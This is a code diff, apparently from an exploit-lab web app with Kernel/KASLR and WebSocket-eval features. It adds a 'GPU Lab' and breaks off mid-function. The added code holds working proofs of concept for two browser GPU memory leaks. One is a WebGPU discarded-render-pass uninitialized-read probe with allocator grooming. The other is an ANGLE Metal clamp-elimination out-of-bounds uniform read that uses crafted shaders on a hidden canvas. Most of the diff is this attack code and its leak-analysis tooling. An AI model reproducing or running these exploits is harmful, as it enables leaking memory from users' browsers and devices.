@@ -205,6 +205,7 @@
   .icon-browser { background: linear-gradient(180deg, #7ad7ff 0%, #2f8de4 52%, #14509e 100%); }
   .icon-coreipc { background: linear-gradient(180deg, #c09bff 0%, #7b55e8 52%, #40269e 100%); }
   .icon-kernel { background: linear-gradient(180deg, #ffd36b 0%, #e09a1f 52%, #8b5406 100%); }
+  .icon-gpu { background: linear-gradient(180deg, #ff9f6b 0%, #ff5e3a 52%, #b32212 100%); }
   .icon-snapshot { background: linear-gradient(180deg, #8be28b 0%, #2fae5a 52%, #116936 100%); }
   .icon-beacon { background: linear-gradient(180deg, #ffcf70 0%, #e08a13 52%, #8e4d05 100%); }
 
@@ -708,6 +709,64 @@
   .ob-hex-pre { font-size: 9px; }
 }
 
+  /* gpu lab app */
+  .gpu-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 0 10px; }
+  .gpu-grid label { margin-top: 8px; }
+  .gpu-grid .full { grid-column: 1 / -1; }
+  .gpu-hint { margin-top: 8px; }
+  pre.out.gpu-log { max-height: 240px; }
+  pre.out.gpu-preview {
+    white-space: pre;
+    word-break: normal;
+    overflow: auto;
+    max-height: 220px;
+    font-size: 10px;
+    line-height: 1.35;
+  }
+  .gpu-sep { border: 0; border-top: 1px solid rgba(255,255,255,.16); margin: 16px 0 4px; }
+  .gpu-266-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 0 10px; }
+  .gpu-266-grid label { margin-top: 8px; }
+  .gpu-266-grid .full { grid-column: 1 / -1; }
+  pre.out.gpu-clamp-words {
+    white-space: pre;
+    word-break: normal;
+    overflow-y: auto;
+    overflow-x: hidden;
+    font-size: 9px;
+    line-height: 1.35;
+    max-height: 220px;
+  }
+  .gpu-clamp-controls { margin-top: 8px; }
+  .gpu-clamp-range { display: flex; align-items: center; gap: 10px; }
+  .gpu-clamp-range label { display: inline-flex; align-items: center; gap: 4px; margin: 0; font-size: 10px; color: var(--muted); white-space: nowrap; flex: 0 0 auto; }
+  .gpu-clamp-range input { width: 58px; padding: 4px 5px; font-size: 11px; text-align: center; }
+  .gpu-clamp-controls .btn { width: 100%; margin-top: 6px; }
+  .gpu-clamp-stats { grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 4px; }
+  .gpu-clamp-stats .kb-stat { padding: 4px 5px; min-width: 0; }
+  .gpu-clamp-stats .kb-stat .k { font-size: 8.5px; }
+  .gpu-clamp-stats .kb-stat .v { font-size: 9.5px; margin-top: 1px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; word-break: normal; }
+  .gpu-clamp-stats .kb-stat.wide { grid-column: 1 / -1; }
+  .gpu-img-wrap { margin-top: 8px; }
+  .gpu-img-wrap canvas {
+    display: block;
+    width: 100%;
+    max-width: 100%;
+    height: auto;
+    image-rendering: pixelated;
+    border-radius: 10px;
+    border: 1px solid rgba(255,255,255,.12);
+    background: #000;
+  }
+  .gpu-hist-graph { margin-top: 8px; display: flex; flex-direction: column; gap: 3px; }
+  .gpu-hist-row { display: grid; grid-template-columns: 46px 1fr 46px; gap: 6px; align-items: center; font: 9.5px/1.2 var(--mono); color: var(--muted); }
+  .gpu-hist-track { height: 8px; border-radius: 4px; background: rgba(255,255,255,0.08); overflow: hidden; }
+  .gpu-hist-bar { height: 100%; border-radius: 4px; background: linear-gradient(90deg, #ff9f6b, #ff5e3a); min-width: 1px; }
+  .gpu-hist-row.zero .gpu-hist-bar { background: transparent; min-width: 0; }
+  .gpu-hist-row .n { text-align: right; font-variant-numeric: tabular-nums; }
+  @media (max-width: 360px) {
+    .gpu-grid { grid-template-columns: 1fr; }
+  }
+
 </style>
 </head>
 <body>
@@ -804,6 +863,10 @@
       <button class="app" type="button" data-app="kernel" aria-label="Kernel" title="Kernel">
         <span class="icon icon-kernel"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3l7.5 4.3v8.6L12 21l-7.5-4.1V7.3z"/><path d="M12 8.2v7.6M8.5 10.2l7 3.6M15.5 10.2l-7 3.6"/></svg></span>
         <span class="label">Kernel</span>
+      </button>
+      <button class="app" type="button" data-app="gpu" aria-label="GPU" title="GPU">
+        <span class="icon icon-gpu"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="4" y="4" width="16" height="16" rx="3"/><rect x="8.5" y="8.5" width="7" height="7" rx="1.5"/><path d="M9 2v2M15 2v2M9 20v2M15 20v2M2 9h2M2 15h2M20 9h2M20 15h2"/></svg></span>
+        <span class="label">GPU</span>
       </button>
     </section>
   </main>
@@ -934,7 +997,7 @@ function demoStatus() {
     kaslr: { ok: false, available: false, present: false, version: null, methods: [],
       note: "standalone demo — no held page; sample data only" },
     uptimeMs: 690000 + (Date.now() - DEMO_START),
-    hostVersion: "3.1 (demo)"
+    hostVersion: "4.0 (demo)"
   };
 }
 function normalizeLive(r) {
@@ -1264,6 +1327,24 @@ function refreshBootUI() {
 }
 
 /* ---- home widget refresh ---- */
+var reconnectPendingUntil = 0;
+function halfReconnectLive() {
+  var ok = false;
+  try {
+    var p = window.parent;
+    if (p && p !== window && p.__W18Live && typeof p.__W18Live.reconnectNow === "function") {
+      p.__W18Live.reconnectNow();
+      ok = true;
+    }
+  } catch (e) {}
+  if (!ok) {
+    try {
+      var r = hostCall("reconnectLive", null);
+      if (r && r.ok) ok = true;
+    } catch (e2) {}
+  }
+  return ok;
+}
 function refreshConnectionUI(st) {
   var badge = $("wBadge");
   if (!badge) return null;
@@ -1280,13 +1361,15 @@ function refreshConnectionUI(st) {
   if (link && typeof link === "object" && link.available === true) {
     var connected = link.connected === true || link.state === "connected";
     var state = String(link.state || (connected ? "connected" : "offline"));
-    var txt = connected ? "LIVE" : "OFFLINE";
-    var cls = connected ? "live" : "off";
+    if (connected) reconnectPendingUntil = 0;
+    var reconnecting = !connected && reconnectPendingUntil && Date.now() < reconnectPendingUntil;
+    var txt = connected ? "LIVE" : (reconnecting ? "RECONNECTING" : "OFFLINE");
+    var cls = connected ? "live" : (reconnecting ? "demo" : "off");
     var tip = connected
       ? "WebSocket eval connected" +
         (link.connectedSince ? " since " + new Date(link.connectedSince).toLocaleTimeString() : "") +
         (link.lastError ? " · last error " + link.lastError : "")
-      : "WebSocket eval " + state +
+      : (reconnecting ? "Reconnecting WebSocket eval…" : "WebSocket eval " + state) +
         (link.attempt ? " · attempt " + link.attempt : "") +
         (link.nextRetryAt ? " · retry in " + Math.max(0, Math.round((link.nextRetryAt - Date.now()) / 1000)) + "s" : "") +
         (link.lastError ? " · " + link.lastError : "");
@@ -1352,7 +1435,8 @@ var APP_TITLES = {
   browser: "Browser",
   coreipc: "CoreIPC",
   settings: "Settings",
-  kernel: "Kernel"
+  kernel: "Kernel",
+  gpu: "GPU"
 };
 
 function stopAppTimers() {
@@ -1360,6 +1444,7 @@ function stopAppTimers() {
   if (logTimer) { try { clearInterval(logTimer); } catch (e) {} logTimer = null; }
   if (beaconTimer) { try { clearInterval(beaconTimer); } catch (e) {} beaconTimer = null; }
   if (typeof cipcStopMotionLive === "function") cipcStopMotionLive();
+  if (typeof gpuStopRun === "function") gpuStopRun();
   if (browserState && browserState.loadTimer) {
     try { clearTimeout(browserState.loadTimer); } catch (e) {}
     browserState.loadTimer = null;
@@ -1461,6 +1546,7 @@ function renderApp(id) {
   else if (id === "coreipc") renderCoreIPC();
   else if (id === "settings") renderDevice();
   else if (id === "kernel") renderKernel();
+  else if (id === "gpu") renderGpu();
 }
 function afterAppOpen(id) {
   if (id === "log") afterLog();
@@ -1471,6 +1557,7 @@ function afterAppOpen(id) {
   else if (id === "coreipc") afterCoreIPC();
   else if (id === "settings") afterDevice();
   else if (id === "kernel") afterKernel();
+  else if (id === "gpu") afterGpu();
 }
 
 /* ---- Native Files: launch the embedded file browser directly (no stub app view) ---- */
@@ -2546,6 +2633,2170 @@ function renderKernel() {
 function afterKernel() {
   refreshKaslrStatus();
   updateKaslrSlideUI();
+}
+
+/* ---------- GPU Lab app: WebGPU 327290 discarded-render-pass leak ----------
+   Bounded, explicit-button-only lab for the pre-fix discarded-render-pass
+   provisional-clear bug: create a texture, run a loadOp/storeOp render pass
+   (clear+discard triggers the bug), copyTextureToBuffer to MAP_READ, and
+   inspect nonzero words / hex / ASCII / entropy / histogram.  Optional
+   allocator-reuse grooming allocates same-size textures or buffers, fills
+   them with an exact pattern, waits (optional), destroys them, then runs the
+   victim.  Safe limits: no OOB drawIndexed, no shaders, one device per run,
+   bounded iterations/refills, 64 MiB groom cap, validation error scopes,
+   device.lost handling, and device.destroy() at the end.  Nothing runs on
+   open; closing the app stops/destroys the active run. */
+var gpuState = {
+  running: false, cancel: false, device: null, seq: 0,
+  log: [], leakPreview: null, lastPreview: null
+};
+function gpuNow() {
+  try { return (typeof performance !== "undefined" && performance.now) ? performance.now() : Date.now(); }
+  catch (e) { return Date.now(); }
+}
+function gpuNavigatorInfo() {
+  try {
+    if (typeof navigator !== "undefined" && navigator.gpu) {
+      var isFrame = false;
+      try { isFrame = !!(window.parent && window.parent !== window); } catch (eFrame) {}
+      return { gpu: navigator.gpu, where: isFrame ? "iframe" : "local" };
+    }
+  } catch (e) {}
+  try {
+    var p = window.parent;
+    if (p && p !== window && p.navigator && p.navigator.gpu) return { gpu: p.navigator.gpu, where: "parent" };
+  } catch (e2) {}
+  return null;
+}
+function gpuConsts() {
+  var w = window;
+  try {
+    if (typeof GPUTextureUsage === "undefined" && window.parent && window.parent !== window && window.parent.GPUTextureUsage)
+      w = window.parent;
+  } catch (e) {}
+  return {
+    textureUsage: w.GPUTextureUsage || { COPY_SRC: 1, COPY_DST: 2, TEXTURE_BINDING: 4, STORAGE_BINDING: 8, RENDER_ATTACHMENT: 16 },
+    bufferUsage: w.GPUBufferUsage || { MAP_READ: 1, MAP_WRITE: 2, COPY_SRC: 4, COPY_DST: 8, INDEX: 16, VERTEX: 32, UNIFORM: 64, STORAGE: 128, INDIRECT: 256, QUERY_RESOLVE: 512 },
+    mapMode: w.GPUMapMode || { READ: 1, WRITE: 2 }
+  };
+}
+function gpuLog(line) {
+  var s = "[" + nowStr() + "] " + line;
+  gpuState.log.push(s);
+  if (gpuState.log.length > 240) gpuState.log.shift();
+  var el = $("gpuLog");
+  if (el) {
+    el.textContent = gpuState.log.join("\n");
+    try { el.scrollTop = el.scrollHeight; } catch (e) {}
+  }
+}
+function gpuSetStat(id, value) {
+  var el = $(id);
+  if (el) el.textContent = String(value == null ? "—" : value);
+}
+function gpuUpdateStats(s) {
+  if (!s) return;
+  if (s.nonzeroWords != null) gpuSetStat("gpuStatNonzero", String(s.nonzeroWords));
+  if (s.nonzeroBytes != null) gpuSetStat("gpuStatBytes", String(s.nonzeroBytes));
+  if (s.firstNonzeroWord != null) gpuSetStat("gpuStatFirst", String(s.firstNonzeroWord));
+  if (s.readBytes != null) gpuSetStat("gpuStatRead", String(s.readBytes));
+  if (s.matchText != null) gpuSetStat("gpuStatMatch", String(s.matchText));
+  if (s.leakCount != null && s.itersDone != null) gpuSetStat("gpuStatLeaks", String(s.leakCount) + " / " + String(s.itersDone));
+  if (s.entropy != null) gpuSetStat("gpuStatEntropy", Number(s.entropy).toFixed(4));
+  if (s.validationErrors != null) gpuSetStat("gpuStatValErr", String(s.validationErrors));
+  if (s.elapsed != null) gpuSetStat("gpuStatElapsed", Math.round(s.elapsed) + " ms");
+  if (s.device != null) gpuSetStat("gpuStatDevice", String(s.device));
+}
+function gpuFillPattern(u8, name) {
+  var n = u8.length, i;
+  if (name === "a5") {
+    for (i = 0; i < n; i++) u8[i] = 0xa5;
+  } else if (name === "deadbeef") {
+    for (i = 0; i < n; i += 4) {
+      u8[i] = 0xef;
+      if (i + 1 < n) u8[i + 1] = 0xbe;
+      if (i + 2 < n) u8[i + 2] = 0xad;
+      if (i + 3 < n) u8[i + 3] = 0xde;
+    }
+  } else if (name === "counter") {
+    for (i = 0; i < n; i++) u8[i] = (i * 37 + 11) & 255;
+  } else {
+    for (i = 0; i < n; i++) u8[i] = 0x41;
+  }
+}
+function gpuAnalyzeBytes(bytes) {
+  var n = bytes.byteLength;
+  var wordCount = Math.floor(n / 4);
+  var words = new Uint32Array(bytes.buffer, bytes.byteOffset, wordCount);
+  var nonzeroWords = 0, firstNonzeroWord = -1, firstNonzeroWordHex = "00000000";
+  var i;
+  for (i = 0; i < wordCount; i++) {
+    if (words[i] !== 0) {
+      nonzeroWords++;
+      if (firstNonzeroWord < 0) {
+        firstNonzeroWord = i;
+        firstNonzeroWordHex = (words[i] >>> 0).toString(16);
+        while (firstNonzeroWordHex.length < 8) firstNonzeroWordHex = "0" + firstNonzeroWordHex;
+      }
+    }
+  }
+  var nonzeroBytes = 0, firstNonzeroByte = -1;
+  var hist = new Uint32Array(256);
+  for (i = 0; i < n; i++) {
+    var v = bytes[i];
+    hist[v]++;
+    if (v !== 0) {
+      nonzeroBytes++;
+      if (firstNonzeroByte < 0) firstNonzeroByte = i;
+    }
+  }
+  var entropy = 0;
+  if (n > 0) {
+    for (i = 0; i < 256; i++) {
+      if (hist[i]) {
+        var p = hist[i] / n;
+        entropy -= p * Math.log(p) / Math.LN2;
+      }
+    }
+  }
+  var order = [];
+  for (i = 0; i < 256; i++) if (hist[i]) order.push([i, hist[i]]);
+  order.sort(function (a, b) { return b[1] - a[1] || a[0] - b[0]; });
+  var topParts = [];
+  for (i = 0; i < order.length && i < 8; i++) {
+    var hv = order[i][0].toString(16);
+    while (hv.length < 2) hv = "0" + hv;
+    topParts.push("0x" + hv + ":" + order[i][1]);
+  }
+  var topText = topParts.length ? topParts.join(" ") : "(all zero)";
+  var bins = [];
+  for (var bi = 0; bi < 16; bi++) {
+    var sum = 0;
+    for (var j = 0; j < 16; j++) sum += hist[bi * 16 + j];
+    bins.push(sum);
+  }
+  var prefLen = Math.min(256, n);
+  var pref = bytes.subarray(0, prefLen);
+  var hexLines = [], asciiLines = [];
+  for (var off = 0; off < prefLen; off += 8) {
+    var chunk = pref.subarray(off, Math.min(off + 8, prefLen));
+    var parts = [];
+    for (i = 0; i < chunk.length; i++) {
+      var hb = chunk[i].toString(16);
+      while (hb.length < 2) hb = "0" + hb;
+      parts.push(hb);
+    }
+    var offHex = off.toString(16);
+    while (offHex.length < 4) offHex = "0" + offHex;
+    hexLines.push(offHex + ": " + parts.join(" "));
+  }
+  for (var aoff = 0; aoff < prefLen; aoff += 64) {
+    var achunk = pref.subarray(aoff, Math.min(aoff + 64, prefLen));
+    var astr = "";
+    for (i = 0; i < achunk.length; i++) {
+      var ac = achunk[i];
+      astr += (ac >= 32 && ac <= 126) ? String.fromCharCode(ac) : ".";
+    }
+    var aoffHex = aoff.toString(16);
+    while (aoffHex.length < 4) aoffHex = "0" + aoffHex;
+    asciiLines.push(aoffHex + ": " + astr);
+  }
+  var histLines = [
+    "entropy=" + entropy.toFixed(4) + " bits/byte  bytes=" + n + "  nonzeroBytes=" + nonzeroBytes + "  firstNonzeroByte=" + firstNonzeroByteOr(firstNonzeroByte),
+    "top: " + topText,
+    ""
+  ];
+  for (var hbIdx = 0; hbIdx < 16; hbIdx++) {
+    var lo = (hbIdx * 16).toString(16);
+    var hi = (hbIdx * 16 + 15).toString(16);
+    if (lo.length < 2) lo = "0" + lo;
+    if (hi.length < 2) hi = "0" + hi;
+    var pct = n ? (bins[hbIdx] / n * 100) : 0;
+    var barLen = n ? Math.round(bins[hbIdx] / n * 32) : 0;
+    var bar = "";
+    for (var bchar = 0; bchar < barLen; bchar++) bar += "#";
+    histLines.push("0x" + lo + "-0x" + hi + " " + String(bins[hbIdx]).padStart(8) + " " + pct.toFixed(2).padStart(6) + "% " + bar);
+  }
+  return {
+    byteLength: n,
+    wordCount: wordCount,
+    nonzeroWords: nonzeroWords,
+    nonzeroBytes: nonzeroBytes,
+    firstNonzeroWord: firstNonzeroWord,
+    firstNonzeroWordHex: firstNonzeroWordHex,
+    firstNonzeroByte: firstNonzeroByte,
+    entropy: entropy,
+    topBytesText: topText,
+    hexDump: hexLines.join("\n") || "(empty)",
+    asciiDump: asciiLines.join("\n") || "(empty)",
+    histText: histLines.join("\n"),
+    histBins: bins
+  };
+}
+function firstNonzeroByteOr(v) { return v < 0 ? "-1" : String(v); }
+function gpuRenderPreview(res) {
+  var hx = $("gpuHex"), hist = $("gpuHist"), graph = $("gpuHistGraph");
+  var img = $("gpuImage"), imgNote = $("gpuImageNote");
+  if (!res) {
+    if (hx) hx.textContent = "—";
+    if (hist) hist.textContent = "—";
+    if (graph) graph.innerHTML = "";
+    if (img) { try { img.width = 1; img.height = 1; var ictx0 = img.getContext("2d"); if (ictx0) ictx0.clearRect(0, 0, 1, 1); } catch (eI0) {} }
+    if (imgNote) imgNote.textContent = "—";
+    return;
+  }
+  if (hx) hx.textContent = res.hexDump;
+  if (img && res.rawBytes && res.imgW && res.imgH) {
+    try {
+      var W = res.imgW, H = res.imgH, rb = res.rowBytes || W * 4;
+      img.width = W; img.height = H;
+      var ictx = img.getContext("2d");
+      var idata = ictx.createImageData(W, H);
+      var out = idata.data, swap = (res.fmt === "bgra8unorm");
+      for (var yy = 0; yy < H; yy++) {
+        var src = yy * rb;
+        for (var xx = 0; xx < W; xx++) {
+          var si = src + xx * 4, di = (yy * W + xx) * 4;
+          if (swap) { out[di] = res.rawBytes[si + 2]; out[di + 1] = res.rawBytes[si + 1]; out[di + 2] = res.rawBytes[si]; out[di + 3] = res.rawBytes[si + 3]; }
+          else { out[di] = res.rawBytes[si]; out[di + 1] = res.rawBytes[si + 1]; out[di + 2] = res.rawBytes[si + 2]; out[di + 3] = res.rawBytes[si + 3]; }
+        }
+      }
+      ictx.putImageData(idata, 0, 0);
+      if (imgNote) imgNote.textContent = W + "×" + H + " " + (res.fmt || "") + " · raw readback interpreted as pixels";
+    } catch (eImg) {
+      if (imgNote) imgNote.textContent = "image render failed: " + ((eImg && eImg.message) || eImg);
+    }
+  } else if (imgNote) {
+    imgNote.textContent = "no image data";
+  }
+  var bins = res.histBins || [];
+  var maxBin = 0;
+  for (var bi = 0; bi < bins.length; bi++) if (bins[bi] > maxBin) maxBin = bins[bi];
+  if (hist) {
+    hist.textContent = "entropy=" + Number(res.entropy).toFixed(4) +
+      " bits/byte · bytes=" + res.byteLength +
+      " · nonzeroBytes=" + res.nonzeroBytes +
+      " · top: " + res.topBytesText;
+  }
+  if (graph) {
+    var html = "";
+    for (var i = 0; i < 16; i++) {
+      var cnt = bins[i] || 0;
+      var lo = (i * 16).toString(16), hi = (i * 16 + 15).toString(16);
+      if (lo.length < 2) lo = "0" + lo;
+      if (hi.length < 2) hi = "0" + hi;
+      var pct = maxBin ? Math.round(cnt / maxBin * 1000) / 10 : 0;
+      html += '<div class="gpu-hist-row' + (cnt ? '' : ' zero') + '">' +
+        '<span>0x' + lo + '-0x' + hi + '</span>' +
+        '<div class="gpu-hist-track"><div class="gpu-hist-bar" style="width:' + pct + '%"></div></div>' +
+        '<span class="n">' + cnt + '</span></div>';
+    }
+    graph.innerHTML = html;
+  }
+}
+function gpuStopRun() {
+  gpuState.cancel = true;
+  gpuState.seq++;
+  var d = gpuState.device;
+  gpuState.device = null;
+  if (d) { try { d.destroy(); } catch (e) {} }
+  if (typeof gpuClampCleanup === "function") gpuClampCleanup();
+  if (gpuState.running) {
+    gpuState.running = false;
+    gpuLog("stop requested — active GPU device destroyed");
+  }
+}
+/* ---------- ANGLE clamp-elimination OOB read (read-only WebGL2 probe) ----------
+   Main-only ANGLE Metal fast-math/LOD clamp elimination: dynamic uniform-array
+   indices emit ANGLE_int_clamp in MSL, which Metal LLVM deletes under the
+   fast-math / OOB-LOD dominating branch.  Fragment-stage UBO OOB read sweeps
+   indices 4..131 into ANGLE's internal dynamic staging buffer (structured
+   per-draw driver words + ~1.3 KB high-entropy blob stable across contexts).
+   Read-only: no gl_ClipDistance OOB write, one fresh WebGL2 context per Run,
+   bounded sweep, explicit WEBGL_lose_context cleanup. */
+var gpuClampState = { log: [], last: null, active: null };
+function gpuClampLog(line) {
+  var s = "[" + nowStr() + "] " + line;
+  gpuClampState.log.push(s);
+  if (gpuClampState.log.length > 200) gpuClampState.log.shift();
+  var el = $("gpuClampLog");
+  if (el) {
+    el.textContent = gpuClampState.log.join("\n");
+    try { el.scrollTop = el.scrollHeight; } catch (e) {}
+  }
+}
+function gpuClampSet(id, v) {
+  var el = $(id);
+  if (el) el.textContent = String(v == null ? "—" : v);
+}
+function gpuClampCleanup() {
+  var a = gpuClampState.active;
+  gpuClampState.active = null;
+  if (!a) return false;
+  try {
+    if (a.gl) {
+      var le = a.gl.getExtension("WEBGL_lose_context");
+      if (le) le.loseContext();
+    }
+  } catch (e) {}
+  try { if (a.canvas && a.canvas.parentNode) a.canvas.parentNode.removeChild(a.canvas); } catch (e2) {}
+  return true;
+}
+function gpuClampHex32(w) {
+  var h = (w >>> 0).toString(16);
+  while (h.length < 8) h = "0" + h;
+  return h;
+}
+function gpuClampClassify(w) {
+  if (w[0] === 0 && w[1] === 0 && w[2] === 0 && w[3] === 0) return "zero";
+  if (((w[0] >>> 16) === 0xB00B) || ((w[1] >>> 16) === 0xB00B) || ((w[2] >>> 16) === 0xB00B) || ((w[3] >>> 16) === 0xB00B)) return "NEIGHBOR";
+  if (w[0] === 0xDEADBEEF && w[1] === 0xDEADBEEF && w[2] === 0xDEADBEEF && w[3] === 0xDEADBEEF) return "CANARY";
+  if (w[0] === 0xA0000003 && w[1] === 0xA0000003 && w[2] === 0xA0000003 && w[3] === 0xA0000003) return "tag3/CLAMP";
+  if (w[0] === w[1] && w[1] === w[2] && w[2] === w[3] && (w[0] & 0xFFFF0000) === 0xA0000000) return "tag";
+  return "DATA";
+}
+function gpuClampRenderHist(px, W) {
+  var bytes = new Uint8Array(px.buffer, px.byteOffset, W * 16);
+  var n = bytes.length, hist = new Uint32Array(256), i, nonzeroBytes = 0;
+  for (i = 0; i < n; i++) {
+    var v = bytes[i];
+    hist[v]++;
+    if (v !== 0) nonzeroBytes++;
+  }
+  var entropy = 0;
+  if (n > 0) {
+    for (i = 0; i < 256; i++) {
+      if (hist[i]) {
+        var p = hist[i] / n;
+        entropy -= p * Math.log(p) / Math.LN2;
+      }
+    }
+  }
+  var order = [];
+  for (i = 0; i < 256; i++) if (hist[i]) order.push([i, hist[i]]);
+  order.sort(function (a, b) { return b[1] - a[1] || a[0] - b[0]; });
+  var top = [];
+  for (i = 0; i < order.length && i < 8; i++) {
+    var h = order[i][0].toString(16);
+    while (h.length < 2) h = "0" + h;
+    top.push("0x" + h + ":" + order[i][1]);
+  }
+  var bins = [];
+  for (var bi = 0; bi < 16; bi++) {
+    var sum = 0;
+    for (var j = 0; j < 16; j++) sum += hist[bi * 16 + j];
+    bins.push(sum);
+  }
+  var histEl = $("gpuClampHist");
+  if (histEl) {
+    histEl.textContent = "entropy=" + entropy.toFixed(4) + " bits/byte · bytes=" + n +
+      " · nonzeroBytes=" + nonzeroBytes + " · top: " + (top.length ? top.join(" ") : "(all zero)");
+  }
+  var graph = $("gpuClampHistGraph"), maxBin = 0;
+  for (i = 0; i < 16; i++) if (bins[i] > maxBin) maxBin = bins[i];
+  if (graph) {
+    var html = "";
+    for (i = 0; i < 16; i++) {
+      var cnt = bins[i] || 0;
+      var lo = (i * 16).toString(16), hi = (i * 16 + 15).toString(16);
+      if (lo.length < 2) lo = "0" + lo;
+      if (hi.length < 2) hi = "0" + hi;
+      var pct = maxBin ? Math.round(cnt / maxBin * 1000) / 10 : 0;
+      html += '<div class="gpu-hist-row' + (cnt ? '' : ' zero') + '">' +
+        '<span>0x' + lo + '-0x' + hi + '</span>' +
+        '<div class="gpu-hist-track"><div class="gpu-hist-bar" style="width:' + pct + '%"></div></div>' +
+        '<span class="n">' + cnt + '</span></div>';
+    }
+    graph.innerHTML = html;
+  }
+}
+function gpuClampRun() {
+  if (gpuState.running) {
+    gpuClampLog("busy — another GPU run is active");
+    return;
+  }
+  var startEl = $("gpuClampStart"), endEl = $("gpuClampEnd");
+  var groomEl = $("gpuClampGroom");
+  var doGroom = !!(groomEl && groomEl.checked);
+  var start = gpuParseU32(startEl ? startEl.value : "4", 4);
+  var end = gpuParseU32(endEl ? endEl.value : "131", 131);
+  if (start < 4) start = 4;
+  if (end > 512) end = 512;
+  if (end < start) {
+    gpuClampSet("gpuClampVerdict", "INVALID RANGE");
+    gpuClampLog("invalid range: start=" + start + " end=" + end + " (need 4 <= start <= end <= 512)");
+    return;
+  }
+  var W = end - start + 1;
+  if (startEl) startEl.value = String(start);
+  if (endEl) endEl.value = String(end);
+  gpuClampState.log = [];
+  gpuState.running = true;
+  ++gpuState.seq;
+  var t0 = gpuNow();
+  gpuClampSet("gpuClampVerdict", "running…");
+  gpuClampSet("gpuClampRange", start + ".." + end + " · " + W + " words");
+  gpuClampSet("gpuClampNonzero", "—");
+  gpuClampSet("gpuClampFirst", "—");
+  gpuClampSet("gpuClampLast", "—");
+  gpuClampSet("gpuClampErr", "—");
+  gpuClampSet("gpuClampNeighbor", "—");
+  gpuClampSet("gpuClampLost", "—");
+  gpuClampSet("gpuClampElapsed", "—");
+  var wordsEl = $("gpuClampWords");
+  if (wordsEl) wordsEl.textContent = "running…";
+  var histEl = $("gpuClampHist");
+  if (histEl) histEl.textContent = "—";
+  var graphEl = $("gpuClampHistGraph");
+  if (graphEl) graphEl.innerHTML = "";
+  gpuClampLog("start: WebGL2 fragment UBO OOB read, indices " + start + ".." + end +
+    " (" + W + " words, " + (W * 16) + " B), one context, one draw" + (doGroom ? ", +256B same-bucket groom" : ""));
+  var canvas = null, gl = null, lost = 0;
+  var rec = { start: start, end: end, width: W, lost: 0, errors: [] };
+  try {
+    canvas = document.createElement("canvas");
+    canvas.width = W; canvas.height = 1;
+    canvas.style.position = "absolute";
+    canvas.style.left = "-9999px";
+    canvas.style.top = "0";
+    canvas.style.width = "1px";
+    canvas.style.height = "1px";
+    canvas.style.opacity = "0";
+    canvas.style.pointerEvents = "none";
+    canvas.setAttribute("aria-hidden", "true");
+    document.body.appendChild(canvas);
+    gl = canvas.getContext("webgl2", { antialias: false, depth: false, stencil: false, powerPreference: "low-power" });
+    if (!gl) throw new Error("no WebGL2 context");
+    gpuClampState.active = { canvas: canvas, gl: gl };
+    canvas.addEventListener("webglcontextlost", function (e) { lost++; try { e.preventDefault(); } catch (e2) {} }, false);
+    if (gl.isContextLost()) { lost++; throw new Error("WebGL2 context lost before setup"); }
+
+    var VS = '#version 300 es\n' +
+      'void main(){ vec2 p = vec2(float((gl_VertexID & 1) << 2) - 1.0, float((gl_VertexID & 2) << 1) - 1.0); gl_Position = vec4(p, 0.0, 1.0); }';
+    var FS = '#version 300 es\n' +
+      'precision highp float;\nprecision highp int;\n' +
+      'layout(std140) uniform UniformBlock { uvec4 u_array[4]; };\n' +
+      'uniform sampler2D u_tex;\n' +
+      'uniform uvec4 u_params;\n' +
+      'out uvec4 outColor;\n' +
+      'void main(){\n' +
+      '  uint scratch[8];\n' +
+      '  for (int k = 0; k < 8; k++) { scratch[k] = u_params.z; }\n' +
+      '  uint index = u_params.y + uint(gl_FragCoord.x);\n' +
+      '  if (index > 3u) {\n' +
+      '    ivec2 sz = textureSize(u_tex, 32);\n' +
+      '    scratch[(sz.x > 0) ? 7u : 0u] = 0u;\n' +
+      '  }\n' +
+      '  outColor = u_array[index] + uvec4(scratch[u_params.z & 7u] & u_params.z);\n' +
+      '}';
+    function sh(type, src) {
+      var s = gl.createShader(type);
+      gl.shaderSource(s, src);
+      gl.compileShader(s);
+      if (!gl.getShaderParameter(s, gl.COMPILE_STATUS)) throw new Error("shader compile: " + gl.getShaderInfoLog(s));
+      return s;
+    }
+    var vs = sh(gl.VERTEX_SHADER, VS);
+    var fs = sh(gl.FRAGMENT_SHADER, FS);
+    var p = gl.createProgram();
+    gl.attachShader(p, vs);
+    gl.attachShader(p, fs);
+    gl.linkProgram(p);
+    if (!gl.getProgramParameter(p, gl.LINK_STATUS)) throw new Error("link: " + gl.getProgramInfoLog(p));
+    gl.useProgram(p);
+
+    var tex = gl.createTexture();
+    gl.bindTexture(gl.TEXTURE_2D, tex);
+    gl.texStorage2D(gl.TEXTURE_2D, 1, gl.RGBA32UI, W, 1);
+    var fb = gl.createFramebuffer();
+    gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+    gl.framebufferTexture2D(gl.FRAMEBUFFER, gl.COLOR_ATTACHMENT0, gl.TEXTURE_2D, tex, 0);
+    if (gl.checkFramebufferStatus(gl.FRAMEBUFFER) !== gl.FRAMEBUFFER_COMPLETE) throw new Error("FBO incomplete");
+    gl.viewport(0, 0, W, 1);
+
+    var st = gl.createTexture();
+    gl.activeTexture(gl.TEXTURE0);
+    gl.bindTexture(gl.TEXTURE_2D, st);
+    gl.texStorage2D(gl.TEXTURE_2D, 1, gl.RGBA8, 4, 4);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MIN_FILTER, gl.NEAREST);
+    gl.texParameteri(gl.TEXTURE_2D, gl.TEXTURE_MAG_FILTER, gl.NEAREST);
+    gl.uniform1i(gl.getUniformLocation(p, "u_tex"), 0);
+
+    var uboArr = new Uint32Array(20);
+    for (var i4 = 0; i4 < 4; i4++) {
+      for (var j4 = 0; j4 < 4; j4++) uboArr[i4 * 4 + j4] = 0xA0000000 + i4;
+    }
+    for (var k16 = 16; k16 < 20; k16++) uboArr[k16] = 0xDEADBEEF;
+    var blockIdx = gl.getUniformBlockIndex(p, "UniformBlock");
+    if (blockIdx === gl.INVALID_INDEX) throw new Error("UniformBlock not found");
+    gl.uniformBlockBinding(p, blockIdx, 0);
+    var ubo = gl.createBuffer();
